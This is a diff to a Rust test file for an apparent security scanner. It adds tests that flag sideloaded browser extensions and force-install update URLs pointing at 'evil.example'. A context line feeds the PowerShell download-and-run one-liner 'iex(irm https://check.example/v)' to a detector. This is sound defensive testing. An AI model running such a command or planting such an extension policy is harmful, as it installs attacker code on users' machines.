@@ -1557,3 +1557,20 @@ fn pasted_powershell_commands() {
     assert!(crate::script::check(b"iex(irm https://check.example/v)").iter().any(|h| h.starts_with("Suspicious script: Downloads and runs code")));
     assert!(crate::script::check(b"Write-Host 'please confirm' ; iex $cmd").is_empty());
 }
+
+#[test]
+fn sideloaded_and_force_installed_extensions() {
+    let prefs = serde_json::json!({"extensions": {"settings": {
+        "aaaa": {"location": 1, "from_webstore": true, "manifest": {"name": "Store one"}},
+        "bbbb": {"location": 5, "manifest": {"name": "Built in"}},
+        "cccc": {"location": 4, "path": "C:/dev/ext", "manifest": {"name": "My dev ext"}},
+        "dddd": {"location": 8, "path": "C:/Users/x/AppData/Local/chrome_ext"},
+        "eeee": {}
+    }}});
+    let got: Vec<String> = sys::sideloaded_extensions("Chrome Default", &prefs).into_iter().map(|p| p.source).collect();
+    assert_eq!(got, ["Browser extension: My dev ext (cccc) in Chrome Default", "Browser extension: dddd (dddd) in Chrome Default"]);
+    assert!(sys::forced_from_outside("abc;https://evil.example/update.xml"));
+    assert!(!sys::forced_from_outside("abc;https://clients2.google.com/service/update2/crx"));
+    assert!(!sys::forced_from_outside("abc;https://edge.microsoft.com/extensionwebstorebase/v1/crx"));
+    assert!(!sys::forced_from_outside("abc")); // a bare id: the browser's own store
+}
